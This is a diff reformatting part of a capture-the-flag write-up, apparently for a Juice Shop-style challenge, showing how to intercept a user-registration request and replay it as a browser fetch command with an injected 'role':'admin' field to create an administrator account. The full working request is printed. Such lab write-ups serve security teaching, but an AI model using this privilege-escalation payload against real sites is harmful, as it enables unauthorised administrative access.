@@ -7,8 +7,9 @@
 4. Submit the form and intercept the POST request to `/api/Users/` in Network tab
 5. Copy the request as fetch command
 6. Modify the request body to include `"role":"admin"` and email/password parameters:
-    - `fetch("https://ctf.juice.cyber.epitest.eu/api/Users/", {
-  "headers": {
+    - 
+    ```
+    fetch("https://ctf.juice.cyber.epitest.eu/api/Users/", { "headers": {
     "accept": "application/json, text/plain, */*",
     "accept-language": "fr-FR,fr;q=0.9,en-US;q=0.8,en;q=0.7",
     "content-type": "application/json",
@@ -20,13 +21,15 @@
     "sec-fetch-mode": "cors",
     "sec-fetch-site": "same-origin",
     "sec-gpc": "1"
-  },
-  "referrer": "https://ctf.juice.cyber.epitest.eu/",
-  "body": "{\"email\":\"testadmin@gmail.com\",\"password\":\"testtest\",\"passwordRepeat\":\"testtesttest\",\"role\":\"admin\",\"securityQuestion\":{\"id\":3,\"question\":\"Mother's birth date? (MM/DD/YY)\",\"createdAt\":\"2025-12-17T08:25:58.253Z\",\"updatedAt\":\"2025-12-17T08:25:58.253Z\"},\"securityAnswer\":\"zzfzfzfzf\"}",
-  "method": "POST",
-  "mode": "cors",
-  "credentials": "include"
-});`
+    },
+    "referrer": "https://ctf.juice.cyber.epitest.eu/",
+    "body": "{\"email\":\"testadmin@gmail.com\",\"password\":\"testtest\",\"passwordRepeat\":\"testtesttest\",\"role\":\"admin\",\"securityQuestion\":{\"id\":3,\"question\":\"Mother's birth date? (MM/DD/YY)\",\"createdAt\":\"2025-12-17T08:25:58.253Z\",\"updatedAt\":\"2025-12-17T08:25:58.253Z\"},\"securityAnswer\":\"zzfzfzfzf\"}",
+    "method": "POST",
+    "mode": "cors",
+    "credentials": "include"
+    });
+    ```
+
 7. Execute the modified fetch command in console
 
 ### Techniques used
